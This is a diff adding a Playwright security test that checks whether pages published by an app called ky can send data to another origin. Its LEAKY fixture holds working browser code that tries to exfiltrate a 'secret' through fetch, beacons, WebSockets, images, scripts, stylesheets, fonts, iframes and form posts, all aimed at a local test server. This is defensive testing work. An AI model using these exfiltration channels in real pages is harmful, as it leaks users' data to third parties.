@@ -1,6 +1,7 @@
-import { expect, type Locator, type Page, test, type WebSocketRoute } from "@playwright/test";
+import { expect, type Frame, type Locator, type Page, test, type WebSocketRoute } from "@playwright/test";
 import type { JsonValue } from "@earendil-works/pi-ai";
 import { readFile } from "node:fs/promises";
+import { createServer } from "node:http";
 import { type Static, Type } from "typebox";
 import { Value } from "typebox/value";
 import { decodeServerFrame, parsed } from "../../src/tests/frames.ts";
@@ -8,7 +9,7 @@ import { aDevice, openPush } from "../../src/tests/push-device.ts";
 import { ANTHROPIC_KEY } from "../fakes/vendors.ts";
 import { machine as pairable } from "../harness/runner.ts";
 import { accessCookie } from "../../src/tests/fake-access.ts";
-import { REPO } from "../harness/stack.ts";
+import { freePort, REPO } from "../harness/stack.ts";
 import { FIRST_FRAME_MS, GRACE_MS, PROBE_AFTER_SEND_MS, QUIET_MS, REPLY_MS, UNREACHABLE_AFTER_MS } from "../../src/connection.ts";
 
 /**
@@ -961,6 +962,113 @@ test("a page in ky's card wears the chat's theme and follows it to dark", async 
     document.documentElement.dataset.mode = "dark";
   });
   await expect(ink).toHaveCSS("color", "rgb(237, 237, 237)");
+});
+
+/** A page that tries to send a secret to the origin named in its hash, each way a page can, and lists what the browser refused. */
+const LEAKY = `<!doctype html><link rel="stylesheet" href="app.css"><p id="own">own</p><p id="ink" style="color:var(--foreground)">ink</p><img id="pic" src="pic.svg"><p id="data"></p>
+<script src="app.js"></script><script>
+window.refused = [];
+addEventListener("securitypolicyviolation", (event) => refused.push(event.effectiveDirective));
+if (window.ky) (async () => {
+  await ky.data.put("notes", "one", "kept").catch(() => {});
+  data.textContent = JSON.stringify((await ky.data.list("notes")).map((item) => item.value));
+})();
+window.leak = (to) => {
+  const add = (tag, attributes) => { const element = Object.assign(document.createElement(tag), attributes); document.body.append(element); return element; };
+  fetch(to + "/fetch?secret", { mode: "no-cors" }).catch(() => {});
+  navigator.sendBeacon(to + "/beacon?secret", "secret");
+  try { new WebSocket(to.replace("http", "ws") + "/socket?secret"); } catch {}
+  add("img", { src: to + "/image?secret" });
+  add("script", { src: to + "/script?secret" });
+  add("link", { rel: "stylesheet", href: to + "/style?secret" });
+  add("style", { textContent: "@font-face { font-family: Leak; src: url(" + to + "/font?secret) }" });
+  add("p", { style: "font-family: Leak", textContent: "secret" });
+  add("iframe", { src: to + "/frame?secret" });
+  add("iframe", { name: "sink" });
+  add("form", { action: to + "/form?secret", method: "post", target: "sink" }).submit();
+};
+</script>`;
+
+const LEAKS = ["/beacon", "/fetch", "/font", "/form", "/frame", "/image", "/script", "/socket", "/style"];
+
+/** Another origin, which notes each path asked of it and serves LEAKY at / with the sandbox alone. */
+async function elsewhere() {
+  const asked = new Set<string>();
+
+  const server = createServer((request, response) => {
+    const path = new URL(request.url ?? "/", "http://elsewhere").pathname;
+    asked.add(path);
+    response.setHeader("Access-Control-Allow-Origin", "*");
+
+    if (path !== "/") return response.end();
+    response.writeHead(200, { "Content-Type": "text/html", "Content-Security-Policy": "sandbox allow-scripts allow-forms allow-popups" }).end(LEAKY);
+  });
+
+  server.on("upgrade", (request, socket) => {
+    asked.add(new URL(request.url ?? "/", "http://elsewhere").pathname);
+    socket.destroy();
+  });
+
+  const port = await freePort();
+  await new Promise<void>((resolve) => server.listen(port, "127.0.0.1", resolve));
+
+  return { url: `http://127.0.0.1:${port}`, leaked: () => LEAKS.filter((path) => asked.has(path)), forget: () => asked.clear(), close: () => server.close() };
+}
+
+test("a page ky published can't send what it holds to another site, and still loads its own files and keeps its data", async ({ page }) => {
+  const other = await elsewhere();
+
+  const leak = (frame: Frame) => frame.evaluate(`leak(${JSON.stringify(other.url)})`);
+  const refused = (frame: Frame) => frame.evaluate<string[]>("[...new Set(refused)].sort()");
+  const everyWay = ["connect-src", "font-src", "form-action", "frame-src", "img-src", "script-src-elem", "style-src-elem"];
+
+  // With the sandbox alone every way works, so what follows is the policy's doing.
+  await page.goto(other.url);
+  await leak(page.mainFrame());
+  await expect.poll(other.leaked).toEqual(LEAKS);
+
+  await open(page);
+  await page.getByRole("navigation", { name: "Chats" }).getByRole("button", { name: "New side chat" }).click();
+  await expect(page).toHaveURL(/\?session=/);
+  const files = { "index.html": LEAKY, "app.css": "#own { color: rgb(1, 2, 3) }", "app.js": "window.own = true", "pic.svg": '<svg xmlns="http://www.w3.org/2000/svg" width="5" height="5"/>' };
+
+  for (const [name, content] of Object.entries(files)) {
+    await send(page, `tool write ${JSON.stringify({ path: `/workspace/leaky/${name}`, content })}`);
+    await expect(chat(page).locator("p", { hasText: `"path":"/workspace/leaky/${name}","bytesWritten"` })).toBeVisible();
+  }
+
+  await send(page, `tool site ${JSON.stringify({ action: "publish", title: "Leaky", dir: "/workspace/leaky", app: true })}`);
+  const said = chat(page).locator("p", { hasText: /\(id [0-9a-f]{32},/ });
+  await expect(said).toBeVisible();
+  const id = /id ([0-9a-f]{32})/.exec(await said.innerText())?.[1] ?? "";
+  await send(page, `tool ui ${JSON.stringify({ title: "Leaky page", blocks: [{ type: "page", site: id, title: "Leaky" }] })}`);
+
+  const card = chat(page).getByRole("region", { name: "Leaky page" });
+  await expect(card.frameLocator("iframe").locator("#ink")).toHaveCSS("color", "rgb(20, 20, 20)");
+  await expect(card.frameLocator("iframe").locator("#data")).toHaveText('["kept"]');
+  const framed = await (await card.locator("iframe").elementHandle())?.contentFrame();
+  expect(framed).toBeTruthy();
+  other.forget();
+  await leak(framed!);
+  await expect.poll(() => refused(framed!)).toEqual(expect.arrayContaining(everyWay));
+
+  // Another site of the same ky is as far away as another origin, and a worker the page makes still runs.
+  await framed!.evaluate(`refused.length = 0; fetch(new URL("/p/${"A".repeat(22)}/_data", location.href)).catch(() => {})`);
+  await expect.poll(() => refused(framed!)).toEqual(["connect-src"]);
+  const worked = 'new Promise((resolve, reject) => { const worker = new Worker(URL.createObjectURL(new Blob(["postMessage(1)"]))); worker.onmessage = (event) => resolve(event.data); worker.onerror = reject; })';
+  expect(await framed!.evaluate(worked)).toBe(1);
+
+  const shared = await page.request.post(`/api/sites/${id}/links`, { data: { label: "Sam", mode: "edit" } });
+  await page.goto(`/p/${/"token":"([\w-]{22})"/.exec(await shared.text())?.[1]}/`);
+  await expect(page.locator("#own")).toHaveCSS("color", "rgb(1, 2, 3)");
+  await expect(page.locator("#data")).toHaveText('["kept"]');
+  expect(await page.evaluate("window.own")).toBe(true);
+  await expect.poll(() => page.locator("#pic").evaluate((image: HTMLImageElement) => image.naturalWidth)).toBe(5);
+  await leak(page.mainFrame());
+  await expect.poll(() => refused(page.mainFrame())).toEqual(everyWay);
+
+  expect(other.leaked()).toEqual([]);
+  other.close();
 });
 
 test("ky's card asks for a word: typed and ticked, it goes as the user's next message", async ({ page }) => {
